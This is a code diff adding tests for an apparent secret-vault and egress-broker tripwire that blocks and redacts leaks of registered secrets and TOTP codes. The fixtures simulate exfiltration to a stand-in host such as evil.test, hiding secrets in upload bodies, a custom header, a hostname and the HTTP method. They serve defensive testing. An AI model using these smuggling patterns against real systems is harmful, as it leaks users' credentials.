@@ -1,4 +1,4 @@
-import { afterAll, beforeAll, describe, expect, test } from "bun:test";
+import { afterAll, beforeAll, describe, expect, setSystemTime, test } from "bun:test";
 import { once } from "node:events";
 import http from "node:http";
 import net from "node:net";
@@ -369,6 +369,50 @@ describe("HostEgressBroker exfiltration tripwire", () => {
     expect(evil.hits.at(-1)?.body.length).toBe(big.length);
     evil.hits.length = 0;
   });
+
+  test("scans bodies sent at once in short steps, one for each turn of everything else", async () => {
+    const vault = vaultFor(allowed.origin);
+    const scannerFor = vault.bodyScanner.bind(vault);
+    let turns = 0;
+    let open = true;
+    const count = () => {
+      turns++;
+      if (open) setImmediate(count);
+    };
+    const steps = new Map<number, number>();
+    let longest = 0;
+    vault.bodyScanner = (url) => {
+      const scanner = scannerFor(url);
+      return (
+        scanner && {
+          push(chunk) {
+            longest = Math.max(longest, chunk.length);
+            steps.set(turns, (steps.get(turns) ?? 0) + 1);
+            return scanner.push(chunk);
+          },
+          end: () => scanner.end(),
+        }
+      );
+    };
+    const own = await HostEgressBroker.start();
+    own.bind("lease-turns", 1, { allowLoopbackOrigins: [evil.origin] }, undefined, vault);
+    count();
+    try {
+      const size = 700 * 1024;
+      const sends = Array.from({ length: 4 }, (_, i) =>
+        viaProxy(own.port, `${evil.origin}/upload`, { body: String(i).repeat(size) }),
+      );
+      expect((await Promise.all(sends)).map((res) => res.status)).toEqual([200, 200, 200, 200]);
+      expect(evil.hits.map((hit) => hit.body).sort()).toEqual(
+        ["0", "1", "2", "3"].map((d) => d.repeat(size)),
+      );
+      expect([longest, Math.max(...steps.values())]).toEqual([16 * 1024, 1]);
+    } finally {
+      open = false;
+      evil.hits.length = 0;
+      await own.close();
+    }
+  });
 });
 
 /** A page whose requests pause for a session with `vault`. */
@@ -453,6 +497,53 @@ describe("a page's requests when the session has a secret", () => {
     await control.close();
   });
 
+  test("a header that may hide a copy waits for what Chrome really sends, and goes nowhere without it", async () => {
+    const { chrome, control, events, verdict } = await pausing(vaultFor("https://app.example.com"));
+    // Chrome drops bytes from the headers of a paused request, here the start of the secret.
+    const rest = SECRET.slice(3);
+    const url = "https://evil.test/beacon";
+    // It says no more of a request made as its page is left.
+    expect(await verdict("left-plain", { url, headers: { "x-api-key": "k-1" } })).toBe(GO);
+    expect(await verdict("left-suspect", { url, headers: { "x-d": rest } })).toBe("AccessDenied");
+    expect(events.map((e) => [e.location, e.encoding])).toEqual([["header", "unscannable"]]);
+    // The receipt says which header it was, not what was left of the secret in it.
+    const [receipt] = control.networkReceipts();
+    expect([receipt?.blockedReason, receipt?.requestHeaders]).toEqual([
+      "exfiltration_unscannable_header",
+      { "x-d": "[REDACTED]" },
+    ]);
+    for (const [requestId, exact, outcome] of [
+      ["late-honest", `caf\u00e9 ${rest}`, GO],
+      ["late-copy", `\u00f0${SECRET}`, "AccessDenied"],
+    ] as const) {
+      const answer = verdict(requestId, { url, headers: { "x-d": rest } }, requestId);
+      await Bun.sleep(30);
+      expect(chrome.asked.some(({ params }) => params.requestId === requestId)).toBe(false);
+      const request = { url, method: "POST", headers: { "x-d": exact } };
+      chrome.say("Network.requestWillBeSent", { requestId, request }, "sess-A");
+      expect([requestId, await answer]).toEqual([requestId, outcome]);
+    }
+    await control.close();
+  });
+
+  test("a page cannot show a secret in the method or the host of a receipt", async () => {
+    const vault = new SecretVault();
+    const allowedOrigins = ["https://app.example.com"];
+    vault.register("lower", "w0rd-pass", { allowedOrigins });
+    vault.register("upper", "W0RD-PASS", { allowedOrigins });
+    const { control, events, verdict } = await pausing(vault);
+    const request = { url: "https://w0rd-pass.evil.test/", method: "W0RD-PASS" };
+    expect(await verdict("r-host", request)).toBe("AccessDenied");
+    const [receipt] = control.networkReceipts();
+    expect([receipt?.method, receipt?.host, receipt?.origin, events[0]?.targetOrigin]).toEqual([
+      "[REDACTED:upper]",
+      "[REDACTED:lower].evil.test",
+      "https://[REDACTED:lower].evil.test",
+      "https://[REDACTED:lower].evil.test",
+    ]);
+    await control.close();
+  });
+
   test("a check that breaks stops the request, and one that was refused stays refused", async () => {
     const { chrome, control, verdict } = await pausing(vaultFor("https://app.example.com"), {
       "Fetch.continueRequest": () => {
@@ -517,6 +608,23 @@ describe("RFC 6238 TOTP secrets", () => {
       location: "body",
     });
     expect(vault.inspectOutbound({ url: "https://login.example.com/mfa", body: `otp=${code}` })).toBe(null);
+  });
+
+  test("a code is guarded from when it is handed out until it stops working, and redacted for good", () => {
+    const vault = new SecretVault();
+    vault.register("otp", RFC_SEED, { allowedOrigins: ["https://login.example.com"], type: "totp" });
+    const isBlocked = () => vault.inspectOutbound({ url: "https://evil.test/?otp=081804" }) !== null;
+    try {
+      setSystemTime(1111111109_000);
+      expect(isBlocked()).toBe(false);
+      expect(vault.resolveForOrigin("otp", "https://login.example.com/mfa")).toBe("081804");
+      expect(isBlocked()).toBe(true);
+      setSystemTime(1111111109_000 + 60_000);
+      expect(isBlocked()).toBe(false);
+      expect(vault.redact("081804")).toBe("[REDACTED:otp]");
+    } finally {
+      setSystemTime();
+    }
   });
 
   test("an issued TOTP code is guarded and redacted in the same encodings as a literal secret", () => {
